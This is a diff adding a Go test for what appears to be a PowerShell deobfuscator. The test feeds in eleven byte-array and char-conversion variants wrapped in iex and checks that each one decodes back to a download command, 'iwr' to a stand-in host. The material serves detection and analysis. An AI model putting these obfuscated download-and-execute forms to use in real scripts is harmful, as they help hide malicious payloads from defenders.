@@ -177,3 +177,35 @@ func TestEncodedCommandInAnyScript(t *testing.T) {
 		}
 	}
 }
+
+const listed = "iwr http://a.example.com/x -OutFile y"
+
+// all is every layer of a Run of src, a line each.
+func all(src string) string {
+	var out []string
+	for _, l := range Run(src, Options{}).Layers {
+		out = append(out, l.Output)
+	}
+	return strings.Join(out, "\n")
+}
+
+func TestByteArrayConversions(t *testing.T) {
+	list := numbers(listed, 0)
+	for _, src := range []string{
+		`try{iex (-join((` + list + `)|%{[System.Char]$_}))}catch{}`,
+		`function d([int[]]$a){return -join [System.Char[]]$a}; iex (d @(` + list + `))`,
+		`$s=@(); foreach($c in @(` + list + `)){$s+=[System.Char]$c}; iex ($s -join '')`,
+		`try{iex (-join [Text.Encoding]::ASCII.GetChars((` + list + `)))}catch{}`,
+		`try{iex (-join((` + list + `)|%{[Microsoft.VisualBasic.Strings]::ChrW($_)}))}catch{}`,
+		`try{iex (-join((` + list + `)|%{[Microsoft.VisualBasic.Strings]::Chr($_)}))}catch{}`,
+		`try{iex (-join((` + list + `)|%{$_ -as [System.Char]}))}catch{}`,
+		`try{iex (-join((` + list + `)|%{[ char ]$_}))}catch{}`,
+		`try{iex (-join((` + list + `)|%{[char]([int]$_)}))}catch{}`,
+		`try{iex (-join((` + list + `)|%{[Convert]::ToChar($_)}))}catch{}`,
+		`try{iex ([string]::Join('',[char[]](` + list + `)))}catch{}`,
+	} {
+		if got := all(src); !strings.Contains(got, listed) {
+			t.Errorf("Run(%q)\n%s", src, got)
+		}
+	}
+}
